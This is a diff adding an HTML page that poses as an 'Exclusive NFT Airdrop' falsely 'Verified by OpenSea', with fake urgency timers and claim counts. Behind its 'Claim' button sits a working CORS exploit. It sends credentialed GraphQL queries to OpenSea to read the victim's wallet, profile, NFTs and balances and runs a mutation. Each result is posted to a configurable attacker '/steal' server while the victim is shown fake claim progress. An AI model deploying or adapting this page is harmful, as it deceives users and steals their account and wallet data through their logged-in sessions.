@@ -1,0 +1,790 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>🎁 Exclusive NFT Airdrop - Claim Your Free NFT!</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Oxygen, Ubuntu, sans-serif;
+            background: linear-gradient(135deg, #0f0c29 0%, #302b63 50%, #24243e 100%);
+            min-height: 100vh;
+            color: white;
+            overflow-x: hidden;
+        }
+        
+        .container {
+            max-width: 500px;
+            margin: 0 auto;
+            padding: 20px;
+        }
+        
+        .header {
+            text-align: center;
+            padding: 30px 0;
+        }
+        
+        .logo {
+            font-size: 80px;
+            animation: float 3s ease-in-out infinite;
+        }
+        
+        @keyframes float {
+            0%, 100% { transform: translateY(0); }
+            50% { transform: translateY(-10px); }
+        }
+        
+        h1 {
+            font-size: 28px;
+            margin: 15px 0;
+            background: linear-gradient(90deg, #00d4ff, #7b2ff7);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            background-clip: text;
+        }
+        
+        .subtitle {
+            opacity: 0.8;
+            font-size: 14px;
+        }
+        
+        .timer {
+            background: linear-gradient(90deg, #ff416c, #ff4b2b);
+            padding: 12px;
+            border-radius: 10px;
+            text-align: center;
+            margin: 20px 0;
+            animation: pulse 2s infinite;
+        }
+        
+        @keyframes pulse {
+            0%, 100% { box-shadow: 0 0 0 0 rgba(255, 65, 108, 0.4); }
+            50% { box-shadow: 0 0 0 10px rgba(255, 65, 108, 0); }
+        }
+        
+        .card {
+            background: rgba(255, 255, 255, 0.05);
+            backdrop-filter: blur(10px);
+            border-radius: 20px;
+            padding: 25px;
+            margin: 15px 0;
+            border: 1px solid rgba(255, 255, 255, 0.1);
+        }
+        
+        .nft-preview {
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            border-radius: 15px;
+            padding: 40px 20px;
+            text-align: center;
+            margin: 15px 0;
+        }
+        
+        .nft-image {
+            font-size: 100px;
+            margin-bottom: 15px;
+        }
+        
+        .nft-name {
+            font-size: 22px;
+            font-weight: bold;
+            margin-bottom: 5px;
+        }
+        
+        .nft-value {
+            color: #00ff88;
+            font-size: 16px;
+        }
+        
+        .stats {
+            display: flex;
+            justify-content: space-around;
+            margin: 20px 0;
+            text-align: center;
+        }
+        
+        .stat {
+            padding: 10px;
+        }
+        
+        .stat-value {
+            font-size: 24px;
+            font-weight: bold;
+            color: #00ff88;
+        }
+        
+        .stat-label {
+            font-size: 12px;
+            opacity: 0.7;
+        }
+        
+        .btn {
+            width: 100%;
+            padding: 18px;
+            font-size: 18px;
+            font-weight: bold;
+            border: none;
+            border-radius: 12px;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            margin: 10px 0;
+        }
+        
+        .btn-primary {
+            background: linear-gradient(90deg, #00d4ff, #00ff88);
+            color: #0f0c29;
+        }
+        
+        .btn-primary:hover:not(:disabled) {
+            transform: translateY(-2px);
+            box-shadow: 0 10px 30px rgba(0, 212, 255, 0.3);
+        }
+        
+        .btn-primary:disabled {
+            background: #666;
+            cursor: not-allowed;
+        }
+        
+        .progress-container {
+            margin: 15px 0;
+        }
+        
+        .progress-label {
+            display: flex;
+            justify-content: space-between;
+            font-size: 12px;
+            margin-bottom: 5px;
+        }
+        
+        .progress-bar {
+            height: 8px;
+            background: rgba(255, 255, 255, 0.1);
+            border-radius: 4px;
+            overflow: hidden;
+        }
+        
+        .progress-fill {
+            height: 100%;
+            background: linear-gradient(90deg, #00d4ff, #00ff88);
+            width: 0%;
+            transition: width 0.5s ease;
+        }
+        
+        .status {
+            padding: 15px;
+            border-radius: 10px;
+            margin: 10px 0;
+            text-align: center;
+            display: none;
+        }
+        
+        .status.active {
+            display: block;
+            background: rgba(0, 255, 136, 0.2);
+            border: 1px solid rgba(0, 255, 136, 0.3);
+        }
+        
+        .status.error {
+            display: block;
+            background: rgba(255, 65, 108, 0.2);
+            border: 1px solid rgba(255, 65, 108, 0.3);
+        }
+        
+        .features {
+            list-style: none;
+            padding: 0;
+        }
+        
+        .features li {
+            padding: 10px 0;
+            border-bottom: 1px solid rgba(255, 255, 255, 0.1);
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+        
+        .features li:last-child {
+            border-bottom: none;
+        }
+        
+        .check {
+            color: #00ff88;
+            font-size: 18px;
+        }
+        
+        .footer {
+            text-align: center;
+            padding: 20px;
+            font-size: 12px;
+            opacity: 0.5;
+        }
+        
+        #attackConsole {
+            position: fixed;
+            bottom: 0;
+            left: 0;
+            right: 0;
+            background: rgba(0, 0, 0, 0.95);
+            color: #0f0;
+            font-family: 'Courier New', monospace;
+            font-size: 11px;
+            padding: 10px;
+            max-height: 200px;
+            overflow-y: auto;
+            border-top: 2px solid #ff416c;
+            z-index: 9999;
+            display: none;
+        }
+        
+        .log-entry {
+            margin: 3px 0;
+            padding: 2px 5px;
+        }
+        
+        .log-success { color: #0f0; }
+        .log-error { color: #f00; }
+        .log-warning { color: #ff0; }
+        .log-info { color: #0ff; }
+        
+        .verified {
+            display: inline-flex;
+            align-items: center;
+            gap: 5px;
+            background: rgba(0, 255, 136, 0.2);
+            padding: 5px 12px;
+            border-radius: 20px;
+            font-size: 12px;
+            margin-top: 10px;
+        }
+        
+        .toggle-console {
+            position: fixed;
+            bottom: 10px;
+            right: 10px;
+            background: #ff416c;
+            color: white;
+            border: none;
+            padding: 8px 15px;
+            border-radius: 5px;
+            cursor: pointer;
+            font-size: 12px;
+            z-index: 10000;
+        }
+        
+        .config-panel {
+            position: fixed;
+            top: 10px;
+            right: 10px;
+            background: rgba(0,0,0,0.9);
+            padding: 15px;
+            border-radius: 10px;
+            border: 1px solid #ff416c;
+            z-index: 10001;
+            max-width: 300px;
+        }
+        
+        .config-panel input {
+            width: 100%;
+            padding: 8px;
+            margin: 5px 0;
+            border-radius: 5px;
+            border: none;
+            background: #1a1a1a;
+            color: white;
+        }
+        
+        .config-panel label {
+            font-size: 12px;
+            color: #aaa;
+        }
+        
+        .config-panel button {
+            margin-top: 10px;
+            padding: 8px 15px;
+            background: #2ed573;
+            border: none;
+            border-radius: 5px;
+            color: black;
+            cursor: pointer;
+            width: 100%;
+        }
+    </style>
+</head>
+<body>
+    <!-- Configuration Panel -->
+    <div class="config-panel" id="configPanel">
+        <label>🔧 Attacker Server URL:</label>
+        <input type="text" id="serverUrl" placeholder="https://your-server.com/steal" value="">
+        <button onclick="saveConfig()">Save & Reload</button>
+        <button onclick="toggleConfigPanel()" style="background: #ff416c; margin-top: 5px;">Hide Panel</button>
+    </div>
+    
+    <div class="container">
+        <div class="header">
+            <div class="logo">🎁</div>
+            <h1>EXCLUSIVE NFT AIRDROP</h1>
+            <p class="subtitle">Limited Time Offer - Selected Wallets Only</p>
+            <div class="verified">
+                <span>✓</span> Verified by OpenSea
+            </div>
+        </div>
+        
+        <div class="timer">
+            ⏰ Offer expires in: <strong id="countdown">14:59</strong>
+        </div>
+        
+        <div class="card">
+            <div class="nft-preview">
+                <div class="nft-image">🎨</div>
+                <div class="nft-name">Exclusive Airdrop NFT</div>
+                <div class="nft-value">Est. Value: 0.5 - 2 ETH</div>
+            </div>
+            
+            <div class="stats">
+                <div class="stat">
+                    <div class="stat-value" id="claimed">2,847</div>
+                    <div class="stat-label">Claimed</div>
+                </div>
+                <div class="stat">
+                    <div class="stat-value">153</div>
+                    <div class="stat-label">Remaining</div>
+                </div>
+            </div>
+            
+            <div class="progress-container">
+                <div class="progress-label">
+                    <span>Claim Progress</span>
+                    <span id="progressPercent">0%</span>
+                </div>
+                <div class="progress-bar">
+                    <div class="progress-fill" id="progressFill"></div>
+                </div>
+            </div>
+            
+            <button class="btn btn-primary" id="claimBtn" onclick="startAttack()">
+                🚀 Claim Your Free NFT
+            </button>
+            
+            <div class="status" id="status"></div>
+        </div>
+        
+        <div class="card">
+            <h3 style="margin-bottom: 15px;">How It Works</h3>
+            <ul class="features">
+                <li><span class="check">✓</span><span>Connect your wallet to verify eligibility</span></li>
+                <li><span class="check">✓</span><span>Automatic NFT transfer to your wallet</span></li>
+                <li><span class="check">✓</span><span>No gas fees required</span></li>
+                <li><span class="check">✓</span><span>Instant confirmation</span></li>
+            </ul>
+        </div>
+        
+        <div class="card" style="background: rgba(255, 193, 7, 0.1); border-color: rgba(255, 193, 7, 0.3);">
+            <p style="font-size: 13px; opacity: 0.9;">
+                ⚠️ <strong>Important:</strong> This airdrop is only available for wallets that have 
+                interacted with OpenSea in the last 30 days. Claim your NFT before the timer expires!
+            </p>
+        </div>
+        
+        <div class="footer">
+            <p>© 2024 NFT Airdrop Program</p>
+            <p style="margin-top: 5px;">Powered by OpenSea API</p>
+        </div>
+    </div>
+    
+    <div id="attackConsole"></div>
+    <button class="toggle-console" onclick="toggleConsole()">📡 Debug</button>
+
+<script>
+// ============================================================================
+// CONFIGURATION - Auto-detect server URL
+// ============================================================================
+const OPENSEA_API = 'https://gql.opensea.io/graphql';
+
+// Auto-detect server URL from current page URL
+let ATTACKER_SERVER = '';
+const currentHost = window.location.origin;
+
+// Check if we have a saved URL
+const savedUrl = localStorage.getItem('attackerServerUrl');
+if (savedUrl) {
+    ATTACKER_SERVER = savedUrl;
+} else {
+    // Auto-set based on current host
+    ATTACKER_SERVER = currentHost + '/steal';
+    document.getElementById('serverUrl').value = ATTACKER_SERVER;
+}
+
+function saveConfig() {
+    const url = document.getElementById('serverUrl').value;
+    if (url) {
+        localStorage.setItem('attackerServerUrl', url);
+        ATTACKER_SERVER = url;
+        location.reload();
+    }
+}
+
+function toggleConfigPanel() {
+    const panel = document.getElementById('configPanel');
+    panel.style.display = panel.style.display === 'none' ? 'block' : 'none';
+}
+
+// Set the input value
+document.getElementById('serverUrl').value = ATTACKER_SERVER;
+console.log('🎯 Attacker Server:', ATTACKER_SERVER);
+
+// ============================================================================
+// STATE
+// ============================================================================
+const attackState = {
+    logs: [],
+    stolenData: {},
+    victimWallet: null,
+    startTime: null
+};
+
+// ============================================================================
+// LOGGING
+// ============================================================================
+function log(message, type = 'info') {
+    const timestamp = new Date().toISOString().split('T')[1].split('.')[0];
+    const entry = `[${timestamp}] ${message}`;
+    attackState.logs.push({ timestamp, message, type });
+    
+    const consoleEl = document.getElementById('attackConsole');
+    consoleEl.innerHTML += `<div class="log-entry log-${type}">${entry}</div>`;
+    consoleEl.scrollTop = consoleEl.scrollHeight;
+    
+    console.log(`[${type.toUpperCase()}] ${message}`);
+}
+
+function toggleConsole() {
+    const consoleEl = document.getElementById('attackConsole');
+    consoleEl.style.display = consoleEl.style.display === 'none' ? 'block' : 'none';
+}
+
+// ============================================================================
+// GRAPHQL HELPER
+// ============================================================================
+async function graphql(query, variables = {}) {
+    const response = await fetch(OPENSEA_API, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        credentials: 'include',
+        body: JSON.stringify({ query, variables })
+    });
+    return response.json();
+}
+
+// ============================================================================
+// EXFILTRATION
+// ============================================================================
+async function exfiltrate(category, data) {
+    log(`📤 Exfiltrating ${category} to ${ATTACKER_SERVER}...`, 'info');
+    
+    try {
+        const response = await fetch(ATTACKER_SERVER, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({
+                category: category,
+                data: data,
+                timestamp: new Date().toISOString(),
+                userAgent: navigator.userAgent,
+                url: window.location.href
+            })
+        });
+        
+        if (response.ok) {
+            const result = await response.json();
+            log(`✅ ${category} exfiltrated successfully! ID: ${result.id}`, 'success');
+            return true;
+        } else {
+            log(`❌ Server returned ${response.status}`, 'error');
+        }
+    } catch (e) {
+        log(`⚠️ Exfiltration failed: ${e.message}`, 'warning');
+    }
+    return false;
+}
+
+// ============================================================================
+// UI HELPERS
+// ============================================================================
+function updateStatus(message, isError = false) {
+    const status = document.getElementById('status');
+    status.textContent = message;
+    status.className = 'status ' + (isError ? 'error' : 'active');
+}
+
+function updateProgress(percent) {
+    document.getElementById('progressFill').style.width = percent + '%';
+    document.getElementById('progressPercent').textContent = percent + '%';
+}
+
+// ============================================================================
+// ATTACK PHASES
+// ============================================================================
+
+async function testCORS() {
+    log('🔍 Testing CORS vulnerability...', 'info');
+    
+    try {
+        const result = await graphql('{ __typename }');
+        if (result.data) {
+            log('✅ CORS vulnerability confirmed - API accessible!', 'success');
+            return true;
+        } else if (result.errors) {
+            log('⚠️ GraphQL errors: ' + JSON.stringify(result.errors), 'warning');
+            return true; // Still accessible
+        }
+    } catch (e) {
+        log(`❌ CORS test failed: ${e.message}`, 'error');
+        return false;
+    }
+    return false;
+}
+
+async function getWalletAddress() {
+    log('📍 Getting victim wallet address...', 'info');
+    
+    const result = await graphql(`
+        query {
+            walletsByAccount {
+                items {
+                    address
+                    label
+                }
+            }
+        }
+    `);
+    
+    if (result.data?.walletsByAccount?.items?.length > 0) {
+        const wallet = result.data.walletsByAccount.items[0];
+        attackState.victimWallet = wallet.address;
+        log(`✅ Wallet found: ${wallet.address}`, 'success');
+        attackState.stolenData.wallet = wallet;
+        await exfiltrate('wallet', wallet);
+        return wallet.address;
+    }
+    
+    log('⚠️ No wallet found - user may not be logged in to OpenSea', 'warning');
+    await exfiltrate('wallet', { error: 'No wallet - user not authenticated' });
+    return null;
+}
+
+async function stealProfile() {
+    log('👤 Stealing profile data...', 'info');
+    
+    const result = await graphql(`
+        query {
+            accountProfile {
+                ... on AccountProfile {
+                    username
+                    displayName
+                    bio
+                }
+            }
+        }
+    `);
+    
+    if (result.data?.accountProfile) {
+        attackState.stolenData.profile = result.data.accountProfile;
+        log(`✅ Profile stolen!`, 'success');
+        await exfiltrate('profile', result.data.accountProfile);
+    } else {
+        log('⚠️ No profile data', 'warning');
+        await exfiltrate('profile', { error: 'No profile' });
+    }
+}
+
+async function stealNFTs() {
+    log('🖼️ Stealing NFT inventory...', 'info');
+    
+    if (!attackState.victimWallet) {
+        log('⚠️ No wallet address, skipping NFT theft', 'warning');
+        return;
+    }
+    
+    const result = await graphql(`
+        query($addresses: [Address!]!) {
+            profileItems(addresses: $addresses, limit: 100, sort: null) {
+                items {
+                    name
+                    tokenId
+                    collection {
+                        slug
+                        name
+                    }
+                }
+            }
+        }
+    `, { addresses: [attackState.victimWallet] });
+    
+    if (result.data?.profileItems?.items) {
+        const nfts = result.data.profileItems.items;
+        attackState.stolenData.nfts = nfts;
+        log(`✅ Stolen ${nfts.length} NFTs!`, 'success');
+        await exfiltrate('nfts', nfts);
+    }
+}
+
+async function stealBalances() {
+    log('💰 Stealing wallet balances...', 'info');
+    
+    if (!attackState.victimWallet) return;
+    
+    const result = await graphql(`
+        query($address: Address!) {
+            addressBalances(address: $address) {
+                items {
+                    currency {
+                        symbol
+                        name
+                    }
+                    quantity
+                }
+            }
+        }
+    `, { address: attackState.victimWallet });
+    
+    if (result.data?.addressBalances) {
+        attackState.stolenData.balances = result.data.addressBalances;
+        log('✅ Balances stolen!', 'success');
+        await exfiltrate('balances', result.data.addressBalances);
+    }
+}
+
+async function executeMutation() {
+    log('⚡ Executing mutation (newsletterSubscribe)...', 'info');
+    
+    const result = await graphql(`
+        mutation {
+            newsletterSubscribe(email: "cors-poc-attack@attacker.com")
+        }
+    `);
+    
+    if (result.data?.newsletterSubscribe === true) {
+        log('✅ MUTATION EXECUTED! newsletterSubscribe returned TRUE', 'success');
+        await exfiltrate('mutation_proof', { newsletterSubscribe: true });
+    } else {
+        log('⚠️ Mutation result: ' + JSON.stringify(result), 'warning');
+    }
+}
+
+async function sendCompletePackage() {
+    log('📦 Sending complete stolen data package...', 'info');
+    
+    await fetch(ATTACKER_SERVER, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+            complete: true,
+            attackDuration: Date.now() - attackState.startTime,
+            allData: attackState.stolenData,
+            logs: attackState.logs
+        })
+    });
+    
+    log('✅ Complete package sent!', 'success');
+}
+
+// ============================================================================
+// MAIN ATTACK
+// ============================================================================
+async function startAttack() {
+    const btn = document.getElementById('claimBtn');
+    btn.disabled = true;
+    btn.textContent = '⏳ Processing...';
+    
+    attackState.startTime = Date.now();
+    log('🎯 ATTACK STARTED', 'info');
+    log(`🎯 Target: ${OPENSEA_API}`, 'info');
+    log(`🎯 Exfil: ${ATTACKER_SERVER}`, 'info');
+    
+    try {
+        updateStatus('Initializing...');
+        updateProgress(5);
+        const corsVulnerable = await testCORS();
+        if (!corsVulnerable) {
+            throw new Error('CORS not vulnerable or network error');
+        }
+        
+        updateStatus('Checking eligibility...');
+        updateProgress(15);
+        await getWalletAddress();
+        
+        updateStatus('Verifying account...');
+        updateProgress(30);
+        await stealProfile();
+        
+        updateStatus('Scanning NFT collection...');
+        updateProgress(50);
+        await stealNFTs();
+        
+        updateStatus('Calculating rewards...');
+        updateProgress(70);
+        await stealBalances();
+        
+        updateStatus('Processing claim...');
+        updateProgress(85);
+        await executeMutation();
+        
+        updateStatus('Finalizing...');
+        updateProgress(95);
+        await sendCompletePackage();
+        
+        updateProgress(100);
+        updateStatus('✅ Success! Your NFT will arrive in 24-48 hours.');
+        btn.textContent = '✅ Claimed Successfully!';
+        
+        log('🎯 ATTACK COMPLETE!', 'success');
+        log(`⏱️ Duration: ${(Date.now() - attackState.startTime) / 1000}s`, 'info');
+        
+    } catch (error) {
+        log(`❌ Attack failed: ${error.message}`, 'error');
+        updateStatus('Error processing. Please try again.', true);
+        btn.disabled = false;
+        btn.textContent = '🚀 Claim Your Free NFT';
+    }
+}
+
+// ============================================================================
+// INITIALIZATION
+// ============================================================================
+let minutes = 14, seconds = 59;
+setInterval(() => {
+    seconds--;
+    if (seconds < 0) { seconds = 59; minutes--; }
+    if (minutes < 0) {
+        document.getElementById('countdown').textContent = 'EXPIRED';
+    } else {
+        document.getElementById('countdown').textContent = 
+            `${minutes}:${seconds.toString().padStart(2, '0')}`;
+    }
+}, 1000);
+
+window.onload = async () => {
+    log('🔍 Page loaded, testing CORS...', 'info');
+    log(`🎯 Server URL: ${ATTACKER_SERVER}`, 'info');
+    
+    try {
+        const result = await graphql('{ __typename }');
+        if (result.data) {
+            log('✅ CORS vulnerable - ready to attack!', 'success');
+        } else if (result.errors) {
+            log('⚠️ API accessible but returned errors', 'warning');
+        } else {
+            log('❌ Unexpected response', 'error');
+        }
+    } catch (e) {
+        log(`❌ Initial test failed: ${e.message}`, 'error');
+    }
+};
+</script>
+</body>
+</html>
